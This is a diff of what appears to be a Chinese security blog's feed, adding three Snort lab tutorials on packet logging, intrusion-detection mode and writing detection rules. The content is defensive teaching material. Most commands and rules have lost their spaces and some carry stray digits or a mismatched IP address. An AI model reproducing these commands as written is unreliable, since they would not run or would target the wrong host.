+<p>数据包中包含的信息有包捕获的时间。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-fecd73b9e22f.webp">
+        <img src="/images/ids/ids-fecd73b9e22f.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 9"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>数据包中可以得知源MAC地址及目的MAC地址。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-378ff363fe17.webp">
+        <img src="/images/ids/ids-378ff363fe17.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 10"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>可得知数据帧所负载的上层协议类型为IP（0x800），总长度为（0x4A）。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-300ebd99b337.webp">
+        <img src="/images/ids/ids-300ebd99b337.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 11"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>可以得知源IP地址为192.168.12.133，目的地址为192.168.12.142。（以实际IP为准）</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-463a999285a7.webp">
+        <img src="/images/ids/ids-463a999285a7.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 12"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>数据包中IP头的TTL值是64，TOS值为0。IP长度为20，IP载荷是60字节。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6b8b017859ab.webp">
+        <img src="/images/ids/ids-6b8b017859ab.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 13"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>得知数据包的传输协议为ICMP。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5b268527e182.webp">
+        <img src="/images/ids/ids-5b268527e182.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 14"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>输入命令cd/var/log/snort，ls查看当前目录下文件内容。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-bf5554fbe718.webp">
+        <img src="/images/ids/ids-bf5554fbe718.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 15"
+             
+             loading="lazy" decoding="async" width="799" height="109"/>
+    </a>
+</div>
+</p>
+<p>在终端中执行命令snort-de-l/var/log/snort命令，该命令含义为启动snort，记录详细信息保存到路径为
+7/var/log/snort目录。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5787b1658b19.webp">
+        <img src="/images/ids/ids-5787b1658b19.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 16"
+             
+             loading="lazy" decoding="async" width="1440" height="874"/>
+    </a>
+</div>
+</p>
+<p>切换到地址为192.168.12.142的主机上，点击开始输入cmd打开命令行，在终端执行命令ping192.168.1.133-t。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-a6daf5166ef2.webp">
+        <img src="/images/ids/ids-a6daf5166ef2.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 17"
+             
+             loading="lazy" decoding="async" width="946" height="472"/>
+    </a>
+</div>
+</p>
+<p>切换回地址为centos7的主机上，看到终端中显示warning信息。因为没有了-v参数，所以数据包信息不会在终端中显示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-7812c7e5d210.webp">
+        <img src="/images/ids/ids-7812c7e5d210.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 18"
+             
+             loading="lazy" decoding="async" width="1440" height="745"/>
+    </a>
+</div>
+</p>
+<p>使用ctrl+c按键结束snort的进程。然后进入目录/var/log/snort，使用命令ls-l查看文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-150638f5d463.webp">
+        <img src="/images/ids/ids-150638f5d463.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 19"
+             
+             loading="lazy" decoding="async" width="778" height="148"/>
+    </a>
+</div>
+</p>
+<p>8成功将snort的记录保存到文件中，而且这是二进制文件。因为系统本身记录的格式就是二进制的，如果再转换成我们能识别的ASCII格式无疑会加重系统负荷，所以Snort在做IDS使用时采用的是二进制格式记录，使用cat命令无法查看。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-4cb85d55ad68.webp">
+        <img src="/images/ids/ids-4cb85d55ad68.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 20"
+             
+             loading="lazy" decoding="async" width="1440" height="605"/>
+    </a>
+</div>
+</p>
+<p>如果想查看所记录的日志就需要使用snort的-r参数。使用snort命令查看日志文件，执行命令snort-dvrsnort.log.1627106534，可以看到刚刚snort抓取的数据包信息，抓包信息可以会有差别，以实际环境为准。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-c90f28367659.webp">
+        <img src="/images/ids/ids-c90f28367659.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 21"
+             
+             loading="lazy" decoding="async" width="1420" height="835"/>
+    </a>
+</div>
+</p>
+<p>使用此命令还可以提取部分感兴趣的数据，例如只读取ICMP包，输入命令snort-dvrsnort.log.1627106534icmp即可，会发现提取的内容全部是ICMP数据包。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-62588c520b1f.webp">
+        <img src="/images/ids/ids-62588c520b1f.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 22"
+             
+             loading="lazy" decoding="async" width="1438" height="697"/>
+    </a>
+</div>
+</p>
+<p>只读取tcp包，输入命令snort-dvrsnort.log.1556524559tcp即可，因为本实验只进行了ping访问，只会有ICMP数据包，这里提取内容不会有数据包，可以将上面的ping操作改为访问192.168.12.133的80端口，然后再筛选tcp协议就会提取出tcp相关内容了。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-bc790b58f25a.webp">
+        <img src="/images/ids/ids-bc790b58f25a.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 23"
+             
+             loading="lazy" decoding="async" width="1440" height="722"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>入侵行为检测</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%85%A5%E4%BE%B5%E8%A1%8C%E4%B8%BA%E6%A3%80%E6%B5%8B/</link>
+      <pubDate>Mon, 23 Nov 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%85%A5%E4%BE%B5%E8%A1%8C%E4%B8%BA%E6%A3%80%E6%B5%8B/</guid>
+      <description>使用 Snort 的入侵检测模式分析网络流量，识别并告警模拟攻击行为。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>掌握Snort网络入侵检测模式的使用方法。</p>
+<h2 id="知识点">【知识点】</h2><p>snort</p>
+<h2 id="实验原理">【实验原理】</h2><p>网络入侵检测模式（NetworkIntrusionDetectionMode）需要载入规则库才能工作。在入侵模式下，Snort并不记录所有捕获的包，而是将包与规则对比，仅当包与某个规则匹配的时候，才会记录日志或产生报警。如果包并不与任何一个规则匹配，那么它将会被悄悄丢弃，并不做任何记录。运行Snort的入侵检测模式的时候，通常会在命令行指定一个配置文件。</p>
+<p>网络入侵检测模式是最复杂的，而且是可配置的。我们可以让Snort分析网络数据流以匹配用户定义的一些规则，并根据检测结果采取一定的动作。</p>
+<p>命令参数介绍：</p>
+<p>-c：这是最常用的选项，用来指定配置文件snort.conf的位置。如果执行该选项，Snort就会去指定路径寻找snort.conf文件。例如，如果snort.conf文件在/etc目录中，我们要用命令行选项“-c/etc/snort.conf”来启动Snort。</p>
+<p>-h：设置本地网络，如192.168.1.0/24。</p>
+<p>-d：显示包的应用层数据。</p>
+<p>-s：使snort把报警消息发送到syslog，默认的设备是LOGAUTHPRIV和LOGALERT。可以修改snort.conf文件修改其配置。</p>
+<p>-A：设置报警方式为full，fast或者none。在full方式下，snort将传统的报警信息格式写入报警文件，报警内容比较详细。在fast方式下，snort只将报警时间，报警内容，报警IP地址和端口号写入文件。在none方式下，系统将关闭报警功能。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>操作系统：Windows7、Centos7</li>
+<li>其他：Snort</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6f220413b8bf.webp">
+        <img src="/images/ids/ids-6f220413b8bf.webp"
+             alt="入侵行为检测：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="616" height="214"/>
+    </a>
+</div>
+</p>
+<h2 id="实验目标">【实验目标】</h2><p>了解snort的网络入侵检测模式，通过使用入侵检测模式来对网卡系统进行监测。</p>
+<h2 id="实验步骤">【实验步骤】</h2><p>登录centos7机器，输入命令startx启动桌面，然后在桌面上启动一个新的终端，输入命令snort-vde-l/var/log/snort/-h192.168.12.0/24-c/etc/snort/snort.conf，启动snort，这条命令会将数据包输出到/var/log/snort目录下。ctrl+c结束掉该进程。</p>
+<p>-h192.168.1.0/24参数作用为只对本地网络进行日志分析。</p>
+<p>-c/etc/snort/snort.conf参数作用为加载/etc/snort/snort.conf该配置文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-71334ea8ec21.webp">
+        <img src="/images/ids/ids-71334ea8ec21.webp"
+             alt="入侵行为检测：【实验步骤】 配图 2"
+             
+             loading="lazy" decoding="async" width="1440" height="897"/>
+    </a>
+</div>
+</p>
+<p>使用vim命令查看snort.conf文件中的具体内容。命令为vim/etc/snort/snort.conf。该文件中包含了许多入侵检测的规则文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-e258953bb0f1.webp">
+        <img src="/images/ids/ids-e258953bb0f1.webp"
+             alt="入侵行为检测：【实验步骤】 配图 3"
+             
+             loading="lazy" decoding="async" width="1440" height="900"/>
+    </a>
+</div>
+</p>
+<p>-l参数可以指定日志文件存放的位置。如果在-l参数后没有指定具体位置。系统自动将日志保存在/var/log/snort目录下，因为在《snort安装与配置》实验中，已经修改过snort.conf文件，其中日志文件保存/var/log/snort文件夹。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-f7ced5c15ea8.webp">
+        <img src="/images/ids/ids-f7ced5c15ea8.webp"
+             alt="入侵行为检测：【实验步骤】 配图 4"
+             
+             loading="lazy" decoding="async" width="1182" height="445"/>
+    </a>
+</div>
+</p>
+<p>首先ls查看/var/log/snort下的日志文件，有日志文件可以将其删除，命令为rm–rf/var/log/snort/snort.log.*。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1530fef7c6eb.webp">
+        <img src="/images/ids/ids-1530fef7c6eb.webp"
+             alt="入侵行为检测：【实验步骤】 配图 5"
+             
+             loading="lazy" decoding="async" width="1089" height="142"/>
+    </a>
+</div>
+</p>
+<p>执行命令snort-c/etc/snort/snort.conf，等待snort初始化完成。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-88fdeb706add.webp">
+        <img src="/images/ids/ids-88fdeb706add.webp"
+             alt="入侵行为检测：【实验步骤】 配图 6"
+             
+             loading="lazy" decoding="async" width="1440" height="905"/>
+    </a>
+</div>
+</p>
+<p>然后重新打开一个终端，进入/var/log/snort的目录，使用ls命令查看该目录下的文件。发现以snort.log.命名的日志文件，已经再次生成。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-24fb13574791.webp">
+        <img src="/images/ids/ids-24fb13574791.webp"
+             alt="入侵行为检测：【实验步骤】 配图 7"
+             
+             loading="lazy" decoding="async" width="973" height="223"/>
+    </a>
+</div>
+</p>
+<p>在启动snort的终端输入Ctrl+c结束snort进程。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1ed3d28ffb15.webp">
+        <img src="/images/ids/ids-1ed3d28ffb15.webp"
+             alt="入侵行为检测：【实验步骤】 配图 8"
+             
+             loading="lazy" decoding="async" width="1099" height="606"/>
+    </a>
+</div>
+</p>
+<p>在终端中切换目录为/home，查看该目录下的文件。并没有snort.log.开头的文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-19cccb7e9259.webp">
+        <img src="/images/ids/ids-19cccb7e9259.webp"
+             alt="入侵行为检测：【实验步骤】 配图 9"
+             
+             loading="lazy" decoding="async" width="660" height="85"/>
+    </a>
+</div>
+</p>
+<p>执行命令snort-l/home/-c/etc/snort/snort.conf。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-4247027b1308.webp">
+        <img src="/images/ids/ids-4247027b1308.webp"
+             alt="入侵行为检测：【实验步骤】 配图 10"
+             
+             loading="lazy" decoding="async" width="1440" height="710"/>
+    </a>
+</div>
+</p>
+<p>使用ctrl+c的组合键结束掉snort的进程。将目录切换到/home目录下。使用ls-l命令查看/home下的文件。在home目录下输出日志文件成功（注意：如果没有看到相关日志文件，可重新打开一个新终端进行查看）。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-df86f146e94c.webp">
+        <img src="/images/ids/ids-df86f146e94c.webp"
+             alt="入侵行为检测：【实验步骤】 配图 11"
+             
+             loading="lazy" decoding="async" width="643" height="142"/>
+    </a>
+</div>
+</p>
+<p>输出插件的作用是将报警数据输出到显示器或转储到文件。所以对于Snort而言输出插件就是系统的主要瓶颈，Snort本身能对封包进行快速读取和分析处理，但是试图将其显示输出，或者存储到数据库中时却有些力不从心。如何将Snort日志记录到一个指定文件呢？我们通过执行命令（假设/var/log/snort/yourfile文件存在）来记录。这里我们对4个输出插件进行简单介绍。</p>
+<p>在入侵检测模式中alert-mode有fast、full、unsock和none四种模式。</p>
+<p>fast：是一种快速简单的输出插件，之所以快是因为它只记录timestamp（时间戳）、signature(特征)、sourceIP、destinationIP、sourceport、destinationport、TCPflags和Protocol。</p>
+<p>full：对每个产生警报的IP将其解码后的包记录下来。与fast不同的是，它记录地更全面。这也是它的预设告警模式。</p>
+<p>unsock：这个插件的作用是建立一个UNIX域管道并向它发送警报。当然其它进程也可对该管道进行监听，目的是实时接收Snort警报数据。注意一点这个功能和Windows系统无法配合使用。</p>
+<p>none：这个插件作用是关闭警报。这里只需要掌握-A参数后面跟的四个参数的含义，了解这四个参数只是让Snort能以不同的方式报警。以fast为例进行简单操作，执行命令snort-Afast。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-abce5e10d328.webp">
+        <img src="/images/ids/ids-abce5e10d328.webp"
+             alt="入侵行为检测：【实验步骤】 配图 12"
+             
+             loading="lazy" decoding="async" width="1440" height="551"/>
+    </a>
+</div>
+</p>
+<p>在windows7虚拟机中ping访问192.168.12.133，执行命令ping192.168.12.133。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-4887160a5f9a.webp">
+        <img src="/images/ids/ids-4887160a5f9a.webp"
+             alt="入侵行为检测：【实验步骤】 配图 13"
+             
+             loading="lazy" decoding="async" width="910" height="568"/>
+    </a>
+</div>
+</p>
+<p>ping访问后回到centos7虚拟机中查看记录输出的数据包，Ctrl+C可结束程序。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-a7a7f51c80e5.webp">
+        <img src="/images/ids/ids-a7a7f51c80e5.webp"
+             alt="入侵行为检测：【实验步骤】 配图 14"
+             
+             loading="lazy" decoding="async" width="1440" height="885"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
       <title>网站篡改应急响应</title>
       <link>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%AB%99%E7%AF%A1%E6%94%B9%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/</link>
       <pubDate>Thu, 19 Nov 2026 09:00:00 +0800</pubDate>
@@ -2687,6 +4186,547 @@ a. 在【筛选当前日志】对话框中的【事件ID】处，输入4634，�
 <li>完成扫描网站漏洞并验证</li>
 </ol>
 <h2 id="实验思考">【实验思考】</h2><p>如何判断网页是否被篡改？</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>入侵检测规则编写</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%85%A5%E4%BE%B5%E6%A3%80%E6%B5%8B%E8%A7%84%E5%88%99%E7%BC%96%E5%86%99/</link>
+      <pubDate>Wed, 18 Nov 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%85%A5%E4%BE%B5%E6%A3%80%E6%B5%8B%E8%A7%84%E5%88%99%E7%BC%96%E5%86%99/</guid>
+      <description>掌握 Snort 规则的语法结构与编写方法，完成自定义检测规则的配置、加载与验证。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>掌握snort规则的编写及应用。</p>
+<h2 id="知识点">【知识点】</h2><p>Snort规则</p>
+<h2 id="实验原理">【实验原理】</h2><p>Snort规则分为两个部分：规则的头部和规则选项。首先，规则头部包含着规则、动作、协议、源地址和目标地址、源端口、目标端口。第二部分是规则选项，它包含着一个警告消息和某数据包有关部分的信息（如果要采取某个动作的话，就应当看一些这种信息）。</p>
+<p>1.规则头</p>
+<p>规则的头部包含规则所做的动作的信息，也包含与包所比对的一些条件。选项部分通常包含一个告警消息以及包的那个部分被用来产生这个消息。一条规则可以用来探测一个或多个类型的入侵活动，一个好的规则可以来探测多种入侵特征。</p>
+<p>在2.x中，只有包和所有相应规则比对后，才根据最严重的情况发出告警。</p>
+<p>2.规则动作</p>
+<p>snort有5个预定义的动作，分别为：</p>
+<p>Alert：alert动作用来在一个数据包符合规则条件时发送报警消息，并记录。</p>
+<p>Log：log动作用来记录数据包，可以记录在文件或者数据库中。</p>
+<p>Pass：snort会直接跳过该包，在设置该动作时可以加快snort的操作速度。</p>
+<p>activate：该动作用来产生报警然后激活其他规则来进行进一步的检验。</p>
+<p>dynamic：该规则动作由其他用activate动作的规则调用。正常情况下不进行数据包的检测。一个动态规则仅能被一个“activate”激活。</p>
+<p>3.协议类型</p>
+<p>Snort当前分析可疑包的ip协议有四种：tcp，udp，icmp和ip。将来可能会更多，例如ARP、IGRP、GRE、OSPF、RIP、IPX等。</p>
+<p>4.IP地址</p>
+<p>规则头的下一个部分处理一个给定规则的ip地址和端口号信息。关键字&quot;any&quot;可以被用来定义任何地址。Snort没有提供根据ip地址查询域名的机制。地址就是由直接的数字型ip地址和一个cidr块组成的。Cidr块指示作用在规则地址和需要检查的进入的任何包的网络掩码。/24表示c类网络，/16表示b类网络，/32表示一个特定的机器的地址。</p>
+<p>例如：192.168.1.0/24代表从192.168.1.1到192.168.1.255的地址块。</p>
+<p>在这个地址范围的任何地址都匹配使用这个192.168.1.0/24标志的规则。这种记法给我们提供了一个很好的方法来表示一个很大的地址空间。</p>
+<p>IP地址可以用非运算符“!”来表示，下面会进行实例介绍。</p>
+<p>5.端口号</p>
+<p>端口号可以用几种方法表示，包括&quot;any&quot;端口、静态端口定义、范围以及通过否定操作符。&ldquo;any&quot;端口是一个通配符，表示任何端口。静态端口定义表示一个单个端口号，例如111表示portmapper，23表示telnet，80表示http等等。端口范围用范围操作符“:”表示。</p>
+<p>范围操作符可以有数种使用方法，如下所示</p>
+<p>：logudpanyany-&gt;192.168.1.0/241:1024</p>
+<p>记录来自任何端口的，目标端口范围在1到1024的udp流。</p>
+<p>logtcpanyany-&gt;192.168.1.0/24:6000</p>
+<p>记录来自任何端口，目标端口小于等于6000的tcp流。</p>
+<p>logtcpany:1024-&gt;192.168.1.0/24500:</p>
+<p>记录来自任何小于等于1024的特权端口，目标端口大于等于500的tcp流。</p>
+<p>端口否定操作符用“!”表示，它可以用于任何规则类型，除了any。表示方法如下所示：</p>
+<p>logtcpanyany-&gt;192.168.1.0/24!6000:6010</p>
+<p>记录除6000到6010端口以外的所有一切</p>
+<p>6.方向操作符</p>
+<p>方向操作符“-&gt;”表示规则所施加的流的方向。方向操作符左边的ip地址和端口号被认为是流来自的源主机，方向操作符右边的ip地址和端口信息是目标主机，还有一个双向操作符“&lt;&gt;”。</p>
+<p>7.规则选项</p>
+<p>规则选项组成了snort入侵检测引擎的核心，既易用又强大还灵活。所有的snort规则选项用分号“；”隔开。规则选项关键字和它们的参数用冒号“:”分开。按照这种写法，snort中有42个规则选项关键字。</p>
+<p>msg：在报警和包日志中打印一个消息。</p>
+<p>logto：把包记录到用户指定的文件中而不是记录到标准输出。</p>
+<p>ttl：检查ip头的ttl的值。</p>
+<p>tos：检查IP头中TOS字段的值。
+3id：检查ip头的分片id值。</p>
+<p>ipoption：查看IP选项字段的特定编码。</p>
+<p>fragbits：检查IP头的分段位。</p>
+<p>dsize：检查包的净荷尺寸的值。</p>
+<p>flags：检查tcpflags的值。</p>
+<p>seq：检查tcp顺序号的值。</p>
+<p>ack：检查tcp应答（acknowledgement）的值。</p>
+<p>window测试TCP窗口域的特殊值。</p>
+<p>itype：检查icmptype的值。</p>
+<p>icode：检查icmpcode的值。</p>
+<p>icmp_id：检查ICMPECHOID的值。</p>
+<p>icmp_seq：检查ICMPECHO顺序号的值。</p>
+<p>content：在包的净荷中搜索指定的样式。</p>
+<p>content：list在数据包载荷中搜索一个模式集合。</p>
+<p>offset：content选项的修饰符，设定开始搜索的位置。</p>
+<p>depth：content选项的修饰符，设定搜索的最大深度。</p>
+<p>nocase：指定对content字符串大小写不敏感。</p>
+<p>session：记录指定会话的应用层信息的内容。</p>
+<p>rpc：监视特定应用/进程调用的RPC服务。</p>
+<p>resp：主动反应（切断连接等）。</p>
+<p>react：响应动作（阻塞web站点）。</p>
+<p>reference：外部攻击参考ids。</p>
+<p>sid：snort规则id。</p>
+<p>rev：规则版本号。</p>
+<p>classtype：规则类别标识。</p>
+<p>priority：规则优先级标识号。</p>
+<p>uricontent：在数据包的URI部分搜索一个内容。</p>
+<p>tag：规则的高级记录行为。</p>
+<p>ip_proto：IP头的协议字段值。</p>
+<p>sameip：判定源IP和目的IP是否相等。</p>
+<p>stateless：忽略流状态的有效性。
+4regex：通配符模式匹配。</p>
+<p>distance：强迫关系模式匹配所跳过的距离。</p>
+<p>within：强迫关系模式匹配所在的范围。</p>
+<p>byte_test：数字模式匹配。</p>
+<p>byte_jump：数字模式测试和偏移量调整。</p>
+<p>flow：这个选项要和TCP流重建联合使用。它允许规则只应用到流量流的某个方向上。这将允许规则只应用到客户端或者服务器端。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>操作系统：Windows7、Centos7</li>
+<li>其他：Snort</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6f220413b8bf.webp">
+        <img src="/images/ids/ids-6f220413b8bf.webp"
+             alt="入侵检测规则编写 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="616" height="214"/>
+    </a>
+</div>
+</p>
+<h2 id="实验目标">【实验目标】</h2><p>对snort在full报警模式下进行入侵检测规则编写，并进行访问验证。</p>
+<h2 id="实验步骤">【实验步骤】</h2><p>进入centos7虚拟机后，输入startx命令打开桌面，然后打开一个终端，规则文件默认存放在/etc/snort/rules目录下，使用cd命令切换到目录下，ls命令进行查看。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-9549e7de89dc.webp">
+        <img src="/images/ids/ids-9549e7de89dc.webp"
+             alt="入侵检测规则编写 配图 2"
+             
+             loading="lazy" decoding="async" width="1260" height="628"/>
+    </a>
+</div>
+</p>
+<p>一个规则文件中可以存放多条规则，每条规则由规则头和规则内容两部分组成。</p>
+<p>使用vim查看rules目录下的local.rules，添加一条对icmp数据包进行设置的规则。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1879c38f6e04.webp">
+        <img src="/images/ids/ids-1879c38f6e04.webp"
+             alt="入侵检测规则编写 配图 3"
+             
+             loading="lazy" decoding="async" width="1327" height="204"/>
+    </a>
+</div>
+</p>
+<p>alert icmp any any -&gt; any any (msg:&ldquo;icmp packet detected&rdquo;;sid:1000001;)，该命令中，alert为动作，icmp为协议，anyany为源地址及端口，–&gt;为方向，anyany为目的地址与端口。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-de150589824b.webp">
+        <img src="/images/ids/ids-de150589824b.webp"
+             alt="入侵检测规则编写 配图 4"
+             
+             loading="lazy" decoding="async" width="943" height="151"/>
+    </a>
+</div>
+</p>
+<p>snort检测数据链路层包的头部来确定包的类型，如果协议类型是其他任何一种，snort检测IP头部来确定协议类型。协议部分仅仅在规则头部的条件中起作用。规则中的选项部分可以附加与协议无关的条件。</p>
+<p>比如添加一条新规则：</p>
+<p>alert icmp any any -&gt; any any (msg:&ldquo;ping with TTL:65&rdquo;;ttl:65;sid:1000002;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-790ea481696c.webp">
+        <img src="/images/ids/ids-790ea481696c.webp"
+             alt="入侵检测规则编写 配图 5"
+             
+             loading="lazy" decoding="async" width="1405" height="205"/>
+    </a>
+</div>
+</p>
+<p>上面规则的含义是，ttl为规则体，匹配数据包中包含的ttl值，如果匹配则会发出报警信息msg。snort规则端口号段设置。</p>
+<p>编写规则对来自1024~2048端口的所有UDP包报警。</p>
+<p>alert udp any 1024:2048 -&gt; any any (msg:&ldquo;some udp ports&rdquo;;sid:1000003;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-cd1a15edd1a3.webp">
+        <img src="/images/ids/ids-cd1a15edd1a3.webp"
+             alt="入侵检测规则编写 配图 6"
+             
+             loading="lazy" decoding="async" width="1411" height="288"/>
+    </a>
+</div>
+</p>
+<p>非运算符举例：“logudp！53–&gt;anyanylogudp”，该规则将记录除了53端口外的其他所有UDP通信。当想检测不包括本网络的数据包时，非运算符很有用，这也意味着信任自己所在网络的所有人。也可以在snort规则中指定一个地址列表，比如，网络中包含2个C类网络：192.168.1.0和192.168.2.0，要对除了这两个网络之外的其他地址应用规则，可以用以下的规则。</p>
+<p>alerticmp<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-ac5bf75d842b.webp">
+        <img src="/images/ids/ids-ac5bf75d842b.webp"
+             alt="入侵检测规则编写 配图 7"
+             
+             loading="lazy" decoding="async" width="1440" height="338"/>
+    </a>
+</div>
+</p>
+<p>snort规则中有两个地址段，其中一个是源地址，另一个是目的地址。在规则头中，源和目的之间的方向操作符十分重要，它指明哪一边的地址和端口是源，哪一边的是目的。可以用以下规则使到web服务器192.168.12.10/32的80端口的TTL为64的数据包触发报警。</p>
+<p>alerttcpanyany-&gt;192.168.12.10/3280(msg:&ldquo;TTL:64&rdquo;;ttl:64;sid:1000005;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-278431e863ec.webp">
+        <img src="/images/ids/ids-278431e863ec.webp"
+             alt="入侵检测规则编写 配图 8"
+             
+             loading="lazy" decoding="async" width="1438" height="370"/>
+    </a>
+</div>
+</p>
+<p>编写规则检测来自C类网络192.168.86.0/24中的telnet服务器（端口23），并包含字符串kali的数据包。</p>
+<p>alerttcp192.168.86.0/2423-&gt;anyany(content:&ldquo;kali&rdquo;;msg:&ldquo;Detectedkali&rdquo;;sid:1000006;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-f1835d9ece1b.webp">
+        <img src="/images/ids/ids-f1835d9ece1b.webp"
+             alt="入侵检测规则编写 配图 9"
+             
+             loading="lazy" decoding="async" width="1440" height="419"/>
+    </a>
+</div>
+</p>
+<p>同类规则也可以用于在该网络中检测来自或者去向任何telnet服务器的包，需要将方向段改为双向。</p>
+<p>alerttcp192.168.86.0/2423&lt;&gt;anyany(content:&ldquo;kali&rdquo;;msg:&ldquo;Detectedkali&rdquo;;sid:1000007;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-8876ed03a0e1.webp">
+        <img src="/images/ids/ids-8876ed03a0e1.webp"
+             alt="入侵检测规则编写 配图 10"
+             
+             loading="lazy" decoding="async" width="1440" height="456"/>
+    </a>
+</div>
+</p>
+<p>snort规则体在规则头后面的一对圆括号里面，属于可选内容，作用是供检测引擎在规则头信息的基础上进一步的分析。规则体中包含多个选项，选项之间用“;”隔开。只有当选项里的条件都满足的时候，规则动作才会被执行。选项都是由关键词来定义的，一些选项中还会包含变量值。一个选项包含关键字和变量值两个主要部分，他们之间用“:”分隔。上面编写的规则中就定义了关键字为msg，字符串“kali”为变量。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-b20a5e7984bc.webp">
+        <img src="/images/ids/ids-b20a5e7984bc.webp"
+             alt="入侵检测规则编写 配图 11"
+             
+             loading="lazy" decoding="async" width="1440" height="539"/>
+    </a>
+</div>
+</p>
+<p>snort中的content关键字介绍：</p>
